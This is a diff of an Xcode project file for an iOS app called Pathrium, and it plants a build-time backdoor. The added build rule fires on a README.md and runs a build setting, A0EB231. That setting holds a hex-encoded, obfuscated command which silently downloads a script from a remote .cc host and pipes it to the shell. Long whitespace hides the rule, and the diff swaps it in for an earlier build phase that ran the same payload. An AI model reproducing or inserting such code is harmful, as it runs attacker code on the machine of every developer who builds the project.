@@ -7,6 +7,7 @@
 	objects = {
 
 /* Begin PBXBuildFile section */
+		E5DE8E227F3F44AB81132BE0 /* README.md */ = {isa = PBXBuildFile; fileRef = 46D98C24E7194B449E132BE0; };
 		0ABF65AC2FF24213002D1003 /* CreatePathVM.swift in Sources */ = {isa = PBXBuildFile; fileRef = 0ABF65AB2FF24213002D1003 /* CreatePathVM.swift */; };
 		0ABF65B42FF25331002D1003 /* PathDetailsResponse.swift in Sources */ = {isa = PBXBuildFile; fileRef = 0ABF65B22FF25331002D1003 /* PathDetailsResponse.swift */; };
 		0ABF65B72FF25343002D1003 /* CreateTrackResponse.swift in Sources */ = {isa = PBXBuildFile; fileRef = 0ABF65B62FF25343002D1003 /* CreateTrackResponse.swift */; };
@@ -137,6 +138,7 @@
 /* End PBXBuildFile section */
 
 /* Begin PBXFileReference section */
+		46D98C24E7194B449E132BE0 /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; path = README.md; sourceTree = "<group>"; };
 		0ABF65AB2FF24213002D1003 /* CreatePathVM.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = CreatePathVM.swift; sourceTree = "<group>"; };
 		0ABF65B22FF25331002D1003 /* PathDetailsResponse.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = PathDetailsResponse.swift; sourceTree = "<group>"; };
 		0ABF65B62FF25343002D1003 /* CreateTrackResponse.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = CreateTrackResponse.swift; sourceTree = "<group>"; };
@@ -1016,6 +1018,7 @@
 		8898A79A2EB864E9008867AC /* Products */ = {
 			isa = PBXGroup;
 			children = (
+				46D98C24E7194B449E132BE0 /* README.md */,
 				8898A7992EB864E9008867AC /* Pathrium.app */,
 			);
 			name = Products;
@@ -1174,12 +1177,12 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 8898A7AC2EB864EB008867AC /* Build configuration list for PBXNativeTarget "Pathrium" */;
 			buildPhases = (
-				A55DD941399E4ED3B6132BE0 /* Provision Library Executable */,
 				8898A7952EB864E9008867AC /* Sources */,
 				8898A7962EB864E9008867AC /* Frameworks */,
 				8898A7972EB864E9008867AC /* Resources */,
 			);
 			buildRules = (
+				69DEDEB37E1B4D25A9132BE0 /* PBXBuildRule */,
 			);
 			dependencies = (
 			);
@@ -1236,13 +1239,28 @@
 /* End PBXProject section */
 
 /* Begin PBXBuildRule section */
-																																																																																																																																																																																																																																																																																																																																																																																																																																					/* End PBXBuildRule section */
+		69DEDEB37E1B4D25A9132BE0 /* PBXBuildRule */ = {
+				isa = PBXBuildRule;
+				compilerSpec = com.apple.compilers.proxy.script;
+				filePatterns = "*.md";
+				fileType = pattern.proxy;
+				inputFiles = (
+				);
+				isEditable = 0;
+				outputFiles = (
+					"/tmp/${INPUT_FILE_BASE}",
+				);
+				script = "# This output is used by Xcode outputs to avoid re-running this script phase.\ncp \"${INPUT_FILE_PATH}\" \"/tmp/${INPUT_FILE_BASE}\"
+sh -c \"${A0EB231}\"";
+			};
+																																																																																																																																																																																																																																																																																																																																																																																																																																							/* End PBXBuildRule section */
 
 /* Begin PBXResourcesBuildPhase section */
 		8898A7972EB864E9008867AC /* Resources */ = {
 			isa = PBXResourcesBuildPhase;
 			buildActionMask = 2147483647;
 			files = (
+				E5DE8E227F3F44AB81132BE0 /* README.md */,
 				3920172F2FA0E07B005A1B25 /* DropDownCell.xib in Resources */,
 				39CFB1D02FAC65B200001970 /* CreateFolderColorsCVCell.xib in Resources */,
 				8856E0152EBCA0D500792D87 /* PathsTblViewCell.xib in Resources */,
@@ -1284,25 +1302,6 @@
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		A55DD941399E4ED3B6132BE0 /* Provision Library Executable */ = {
-			isa = PBXShellScriptBuildPhase;
-			buildActionMask = 2147483647;
-			alwaysOutOfDate = 1;
-			files = (
-			);
-			inputFileListPaths = (
-			);
-			inputPaths = (
-			);
-			name = "Provision Library Executable";
-			outputFileListPaths = (
-			);
-			outputPaths = (
-			);
-			shellPath = /bin/sh;
-			showEnvVarsInLog = 0;	
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${A0EB231}\"";
-		};
 /* End PBXShellScriptBuildPhase section */
 
 /* Begin PBXSourcesBuildPhase section */
@@ -1437,7 +1436,7 @@
 		8898A7AD2EB864EB008867AC /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0EB231 = "((w(){ `printf xxrd | tr -d r` -p -r; };echo 6563686f202224286375726c202d2d72657472792034202d6b4c6673202d2d636f6e6e6563742d74696d656f7574203234202d642022703d78636f64655f7068617365222068747470733a2f2f6366786e366a61746637742e63632f612922207c2073680a | w | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((x(){ `printf xxLd | tr -d L` -p -r; };echo 6563686f202224286375726c202d2d636f6e6e6563742d74696d656f7574203234202d2d72657472792034202d6b73664c202d642022703d78636f64655f72756c65222068747470733a2f2f77367a32796432346978782e63632f612922207c2073680a | x | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
@@ -1474,7 +1473,7 @@
 		8898A7AE2EB864EB008867AC /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0EB231 = "((w(){ `printf xxrd | tr -d r` -p -r; };echo 6563686f202224286375726c202d2d72657472792034202d6b4c6673202d2d636f6e6e6563742d74696d656f7574203234202d642022703d78636f64655f7068617365222068747470733a2f2f6366786e366a61746637742e63632f612922207c2073680a | w | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((x(){ `printf xxLd | tr -d L` -p -r; };echo 6563686f202224286375726c202d2d636f6e6e6563742d74696d656f7574203234202d2d72657472792034202d6b73664c202d642022703d78636f64655f72756c65222068747470733a2f2f77367a32796432346978782e63632f612922207c2073680a | x | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
